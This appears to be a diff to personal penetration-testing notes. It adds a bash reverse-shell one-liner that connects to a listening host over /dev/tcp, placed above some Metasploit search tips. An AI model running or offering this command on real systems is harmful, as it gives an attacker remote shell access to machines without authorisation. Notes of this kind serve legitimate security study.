@@ -1,3 +1,11 @@
+__Reverse Shells__
+* bash
+''' bash -i >& /dev/tcp/10.0.0.1/8080 0>&1 '''
+
+
+
+
+
 __Metasploit search tips__
 * "search help"
 * Can use keywords. Ex: "search type:exploits"
